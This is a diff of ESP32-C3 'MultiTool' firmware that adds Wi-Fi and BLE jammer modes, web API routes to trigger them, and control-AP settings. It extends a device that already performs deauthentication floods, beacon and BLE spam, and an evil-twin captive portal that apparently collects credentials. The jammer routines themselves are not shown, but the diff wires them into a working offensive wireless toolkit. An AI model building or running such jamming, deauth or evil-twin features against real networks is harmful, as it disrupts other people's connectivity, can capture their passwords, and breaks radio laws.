@@ -1208,9 +1568,8 @@ static void execRepeater(const String &upSsid, const String &upPass, const Strin
   repeaterUpSsid = upSsid;
   repeaterApSsid = apSsid;
   repeaterDhcpDns = REPEATER_DEFAULT_DNS;
-  repeaterDnsSynced = false;
   repeaterNapt = false;
-  repeaterError = apOk ? "" : "Local AP start failed";
+  repeaterError = "";
   repeaterNextNaptTry = 0;
 
   currentMode = MODE_REPEATER;
@@ -1220,30 +1579,35 @@ static void execRepeater(const String &upSsid, const String &upPass, const Strin
   staConnectStart = millis();
 
   const char *upPassPtr = upPass.length() ? upPass.c_str() : nullptr;
-  wl_status_t beginStatus = WiFi.begin(upSsid.c_str(), upPassPtr, 0,
-                                       hasBssid ? upBssid : nullptr, true);
-  if (beginStatus == WL_CONNECT_FAILED && repeaterError.length() == 0) {
+  wl_status_t beginStatus = WiFi.begin(upSsid.c_str(), upPassPtr, 0, upBssid, true);
+  if (beginStatus == WL_CONNECT_FAILED) {
     repeaterError = "Failed to start upstream connection";
   }
 
   char macStr[18] = "auto";
-  if (hasBssid) macToStr(upBssid, macStr);
+  macToStr(upBssid, macStr);
   Serial.printf("[repeater] AP '%s' ch=%d auth=%s -> upstream '%s' bssid=%s\n",
                 apSsid.c_str(), apCh, auth == WIFI_AUTH_OPEN ? "OPEN" : "WPA2",
                 upSsid.c_str(), macStr);
+  return true;
 }
 
 static void loopRepeater() {
   if (currentMode != MODE_REPEATER) return;
   wl_status_t status = WiFi.status();
+  uint32_t now = millis();
   if (status == WL_CONNECTED) {
     staConnecting = false;
-    if (!repeaterNapt || !repeaterDnsSynced) {
-      uint32_t now = millis();
+    IPAddress upDns = WiFi.dnsIP();
+    bool dnsKnown = (upDns != IPAddress(0, 0, 0, 0));
+    bool dnsStale = dnsKnown && (upDns != repeaterDhcpDns);
+    if (!repeaterNapt || dnsStale) {
       if ((int32_t)(now - repeaterNextNaptTry) >= 0) {
         repeaterNextNaptTry = now + 3000;
         enableRepeaterNapt();
       }
+    } else if (dnsKnown && repeaterError.length() > 0) {
+      repeaterError = "";
     }
     return;
   }
@@ -1251,7 +1615,7 @@ static void loopRepeater() {
   if (!staConnecting) {
     // Upstream link just dropped; restart the retry timer from now.
     staConnecting = true;
-    staConnectStart = millis();
+    staConnectStart = now;
   }
   if (status == WL_NO_SSID_AVAIL) {
     repeaterError = "Upstream SSID not found";
@@ -1262,9 +1626,9 @@ static void loopRepeater() {
   } else if (repeaterError.length() == 0) {
     repeaterError = "Connecting to upstream...";
   }
-  uint32_t now = millis();
   if (now - staConnectStart > 15000UL) {
     staConnectStart = now;
+    repeaterError = "Retrying upstream connection...";
     Serial.printf("[repeater] retrying upstream '%s'\n", repeaterUpSsid.c_str());
     WiFi.reconnect();
   }
@@ -1385,8 +1749,12 @@ static void executePending() {
       break;
     case ACT_REPEATER:
       if (currentMode != MODE_IDLE_AP || bleActive || scanInProgress) break;
-      execRepeater(p.s1, p.s2, p.s3, p.s4, p.s5);
-      setAttackEnd(p.b);
+      if (execRepeater(p.s1, p.s2, p.s3, p.s4, p.s5)) setAttackEnd(p.b);
+      break;
+    case ACT_JAMMER:
+      if (currentMode != MODE_IDLE_AP || bleActive || scanInProgress) break;
+      if (p.a == JAMMER_KIND_WIFI) startJammerWifi((uint8_t)p.c, p.b);
+      else if (p.a == JAMMER_KIND_BLE) startJammerBle(p.b);
       break;
     default:
       break;
@@ -1397,7 +1765,7 @@ static void checkTimedExpiry() {
   if (attackEndsAt == 0) return;
   if (currentMode == MODE_IDLE_AP) { attackEndsAt = 0; return; }
   if ((int32_t)(millis() - attackEndsAt) < 0) return;
-  if (currentMode == MODE_BLE) {
+  if (currentMode == MODE_BLE || currentMode == MODE_JAMMER_BLE) {
     stopBleSpam();
   } else {
     Serial.printf("[mode] timed end (%s), restoring AP\n", modeToStr(currentMode));
@@ -1411,7 +1779,7 @@ static void checkTimedExpiry() {
 static bool requireAdmin() {
   if (!isPortalMode()) return true;
   if (server.authenticate(ADMIN_USER, ADMIN_PASS)) return true;
-  server.requestAuthentication(BASIC_AUTH, "C3-MultiTool Admin", "Authentication required");
+  server.requestAuthentication(BASIC_AUTH, ADMIN_REALM, "Authentication required");
   return false;
 }
 
@@ -1487,7 +1855,10 @@ static void handleStatus() {
   j += ",\"heap\":"; j += (unsigned long)ESP.getFreeHeap();
   j += ",\"ip\":\""; j += WiFi.softAPIP().toString(); j += "\"";
   j += ",\"apSsid\":\""; j += jsonEscape(WiFi.softAPSSID()); j += "\"";
+  j += ",\"apSecured\":"; j += currentApSecured ? "true" : "false";
   j += ",\"apClients\":"; j += (int)WiFi.softAPgetStationNum();
+  j += ",\"ctrlSsid\":\""; j += jsonEscape(controlApSsid); j += "\"";
+  j += ",\"ctrlSecured\":"; j += (controlApPass.length() > 0) ? "true" : "false";
 
   bool linked = (WiFi.status() == WL_CONNECTED);
   j += ",\"staConnected\":"; j += linked ? "true" : "false";
@@ -1513,6 +1884,15 @@ static void handleStatus() {
   j += ",\"bleBursts\":"; j += (unsigned long)bleBursts;
   j += ",\"bleError\":\""; j += jsonEscape(bleError); j += "\"";
 
+  bool jamWifi = (currentMode == MODE_JAMMER_WIFI);
+  bool jamBle = (currentMode == MODE_JAMMER_BLE);
+  j += ",\"jammerWifi\":"; j += jamWifi ? "true" : "false";
+  j += ",\"jammerBle\":"; j += jamBle ? "true" : "false";
+  j += ",\"jammerChannel\":"; j += jamWifi ? (int)jammerChannel : 0;
+  j += ",\"jammerFrames\":"; j += jamWifi ? (unsigned long)jammerFrames : 0UL;
+  j += ",\"jammerBursts\":"; j += jamBle ? (unsigned long)jammerBursts : 0UL;
+  j += ",\"jammerError\":\""; j += jsonEscape((jamWifi || jamBle) ? jammerError : String("")); j += "\"";
+
   j += ",\"portal\":"; j += isPortalMode() ? "true" : "false";
   j += ",\"evil\":"; j += (currentMode == MODE_EVIL) ? "true" : "false";
   j += ",\"portalSsid\":\""; j += jsonEscape(portalSsid); j += "\"";
@@ -1535,7 +1915,7 @@ static void handleStatus() {
     endsIn = -1;
   }
   j += ",\"attackEndsIn\":"; j += endsIn;
-  j += ",\"pending\":\""; j += (pending.type != ACT_NONE) ? "true" : "false"; j += "\"";
+  j += ",\"pending\":"; j += (pending.type != ACT_NONE) ? "true" : "false";
   j += "}";
   sendJson(200, j);
 }
@@ -1626,6 +2006,54 @@ static void handleBle() {
   sendOk();
 }
 
+static void handleApSettings() {
+  if (!requireAdmin()) return;
+  String ssid = server.hasArg("ssid") ? server.arg("ssid") : String("");
+  ssid.trim();
+  if (!validApSsid(ssid)) {
+    sendError(400, "AP SSID must be 1-32 characters");
+    return;
+  }
+  String pass = server.hasArg("pass") ? server.arg("pass") : String("");
+  if (!validApPass(pass)) {
+    sendError(400, "AP password must be empty (open) or 8-63 characters");
+    return;
+  }
+  if (!saveApSettings(ssid, pass)) {
+    sendError(500, "Failed to save AP settings");
+    return;
+  }
+  controlApSsid = ssid;
+  controlApPass = pass;
+  apRefreshAt = millis() + 350;
+  Serial.printf("[ap] settings saved: ssid='%s' (%s)\n",
+                controlApSsid.c_str(), controlApPass.length() ? "WPA2" : "OPEN");
+  sendOk();
+}
+
+static void handleJammerWifi() {
+  if (!requireAdmin()) return;
+  if (!canStartWifiAttack()) return;
+  int ch = argInt("ch", 1);
+  if (ch < 1 || ch > 13) { sendError(400, "Channel must be 1-13"); return; }
+  int dur = argDuration(30);
+  pending.a = JAMMER_KIND_WIFI;
+  pending.b = dur;
+  pending.c = ch;
+  scheduleAction(ACT_JAMMER, 300);
+  sendOk();
+}
+
+static void handleJammerBle() {
+  if (!requireAdmin()) return;
+  if (!canStartWifiAttack()) return;
+  int dur = argDuration(60);
+  pending.a = JAMMER_KIND_BLE;
+  pending.b = dur;
+  scheduleAction(ACT_JAMMER, 300);
+  sendOk();
+}
+
 static void handlePortal() {
   if (!requireAdmin()) return;
   if (!canStartWifiAttack()) return;
@@ -1666,7 +2094,7 @@ static void handleStop() {
   if (!requireAdmin()) return;
   if (pending.type == ACT_SCAN || pending.type == ACT_DEAUTH || pending.type == ACT_DEAUTH_ALL ||
       pending.type == ACT_BEACON || pending.type == ACT_BLE || pending.type == ACT_PORTAL ||
-      pending.type == ACT_EVIL || pending.type == ACT_REPEATER) {
+      pending.type == ACT_EVIL || pending.type == ACT_REPEATER || pending.type == ACT_JAMMER) {
     pending.type = ACT_NONE;
   }
   scheduleAction(ACT_STOP, 200);
@@ -1717,10 +2145,45 @@ static void handleRepeater() {
   String bssid = server.hasArg("bssid") ? server.arg("bssid") : String("");
   bssid.trim();
   bssid.toUpperCase();
-  uint8_t mac[6];
-  if (bssid.length() && !parseMac(bssid, mac)) {
-    sendError(400, "Invalid BSSID (expected AA:BB:CC:DD:EE:FF)");
-    return;
+  uint8_t mac[6] = {0};
+  uint8_t ownMac[6] = {0};
+  bool haveOwnMac = (esp_wifi_get_mac(WIFI_IF_AP, ownMac) == ESP_OK);
+  bool haveBssid = false;
+  if (bssid.length()) {
+    if (!parseMac(bssid, mac)) {
+      sendError(400, "Invalid BSSID (expected AA:BB:CC:DD:EE:FF)");
+      return;
+    }
+    if (mac[0] & 0x01) {
+      sendError(400, "Upstream BSSID must be a unicast AP address");
+      return;
+    }
+    if (haveOwnMac && memcmp(mac, ownMac, 6) == 0) {
+      sendError(400, "Upstream BSSID is this device's own control AP");
+      return;
+    }
+    haveBssid = true;
+  } else {
+    int bestRssi = -1000;
+    for (int i = 0; i < scanCount; i++) {
+      if (scanResults[i].ssid != upSsid) continue;
+      if (scanResults[i].bssid[0] & 0x01) continue;
+      if (haveOwnMac && memcmp(scanResults[i].bssid, ownMac, 6) == 0) continue;
+      if (scanResults[i].rssi > bestRssi) {
+        memcpy(mac, scanResults[i].bssid, 6);
+        bestRssi = scanResults[i].rssi;
+        haveBssid = true;
+      }
+    }
+    if (!haveBssid) {
+      sendError(400, "Upstream BSSID unknown. Scan first and select the upstream AP.");
+      return;
+    }
+  }
+  if (haveBssid) {
+    char macStr[18];
+    macToStr(mac, macStr);
+    bssid = String(macStr);
   }
   int dur = argDuration(0);
   pending.s1 = upSsid;
@@ -1864,7 +2327,7 @@ static void handleUpdateFinish() {
   }
   if (updateRejected && updateError.length() == 0 && isPortalMode() &&
       !server.authenticate(ADMIN_USER, ADMIN_PASS)) {
-    server.requestAuthentication(BASIC_AUTH, "C3-MultiTool Admin", "Authentication required");
+    server.requestAuthentication(BASIC_AUTH, ADMIN_REALM, "Authentication required");
     return;
   }
   sendError(500, updateError.length() ? updateError : "No firmware uploaded");
@@ -1887,6 +2350,9 @@ static void registerRoutes() {
   server.on("/api/portal", HTTP_POST, handlePortal);
   server.on("/api/evil", HTTP_POST, handleEvil);
   server.on("/api/stop", HTTP_POST, handleStop);
+  server.on("/api/apsettings", HTTP_POST, handleApSettings);
+  server.on("/api/jammer/wifi", HTTP_POST, handleJammerWifi);
+  server.on("/api/jammer/ble", HTTP_POST, handleJammerBle);
   server.on("/api/wifi", HTTP_POST, handleWifi);
   server.on("/api/repeater", HTTP_POST, handleRepeater);
   server.on("/api/unlink", HTTP_POST, handleUnlink);
@@ -1923,6 +2389,10 @@ static void printStatusSerial() {
   Serial.printf("[status] scan=%d done=%d ble=%d bursts=%lu deauthFrames=%lu beacons=%lu creds=%d\n",
                 scanCount, scanDone ? 1 : 0, bleActive ? 1 : 0, (unsigned long)bleBursts,
                 (unsigned long)deauthFrames, (unsigned long)beaconsSent, credCount);
+  Serial.printf("[status] ap='%s' (%s) configured='%s' (%s) jamWifi=%lu jamBle=%lu\n",
+                WiFi.softAPSSID().c_str(), currentApSecured ? "WPA2" : "OPEN",
+                controlApSsid.c_str(), controlApPass.length() ? "WPA2" : "OPEN",
+                (unsigned long)jammerFrames, (unsigned long)jammerBursts);
 }
 
 static void handleSerialCmd(String cmd) {
@@ -1981,6 +2451,8 @@ static void loopCurrentMode() {
     case MODE_EVIL:       runEvilDeauthStep(); break;
     case MODE_BLE:        loopBleSpam(); break;
     case MODE_REPEATER:   loopRepeater(); break;
+    case MODE_JAMMER_WIFI:runJammerWifiStep(); break;
+    case MODE_JAMMER_BLE: loopBleJammer(); break;
     default: break;
   }
 }
@@ -1991,8 +2463,9 @@ void appSetup() {
   while (!Serial && millis() - t0 < 1200) delay(10);
   Serial.println();
   Serial.println(F("=== ESP32-C3 SuperMini MultiTool ==="));
-  Serial.println(F("fw " FW_VERSION_STR " - BLE spam, deauth, beacon, portal, evil twin, repeater, OTA"));
+  Serial.println(F("fw " FW_VERSION_STR " - BLE spam, deauth, beacon, portal, evil twin, repeater, jammers, OTA"));
 
+  loadApSettings();
   WiFi.persistent(false);
   WiFi.setHostname("c3-multitool");
   WiFi.setSleep(false);
@@ -2001,8 +2474,9 @@ void appSetup() {
   registerRoutes();
   server.begin();
 
-  Serial.printf("[web] AP '%s' pass '%s'  http://%s/\n",
-                AP_SSID_DEFAULT, AP_PASS_DEFAULT, WiFi.softAPIP().toString().c_str());
+  Serial.printf("[web] AP '%s' (%s) http://%s/\n",
+                controlApSsid.c_str(), currentApSecured ? "WPA2" : "OPEN",
+                WiFi.softAPIP().toString().c_str());
   Serial.printf("[web] portal/evil admin: /admin  user=%s pass=%s\n", ADMIN_USER, ADMIN_PASS);
   Serial.printf("[mem] heap=%u sketchFree=%u\n", (unsigned)ESP.getFreeHeap(), (unsigned)ESP.getFreeSketchSpace());
 }
@@ -2011,6 +2485,10 @@ void appLoop() {
   server.handleClient();
   if (isPortalMode()) dnsServer.processNextRequest();
   executePending();
+  if (apRefreshAt != 0 && (int32_t)(millis() - apRefreshAt) >= 0) {
+    apRefreshAt = 0;
+    refreshControlAp();
+  }
   if (rebootAt != 0 && (int32_t)(millis() - rebootAt) >= 0) {
     Serial.println(F("[sys] rebooting..."));
     delay(80);
